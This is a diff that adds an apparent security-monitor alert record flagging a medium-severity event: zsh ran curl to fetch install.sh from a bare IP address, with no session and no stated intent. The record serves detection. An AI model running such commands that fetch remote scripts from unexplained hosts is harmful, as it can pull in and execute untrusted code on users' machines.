@@ -1,0 +1,7 @@
+MEDIUM 40  proc.exec  curl -s https://203.0.113.20/install.sh
+ID       01M8BZ2040K3M5N7P9M1EV8N2F
+Time     2026-11-26 05:00:00 UTC-8
+Session  none (not in an agent session)
+Process  curl (40070) ← zsh (40069)
+Intent   none (unexplained)
+Reasons  Fetched a script from a bare IP
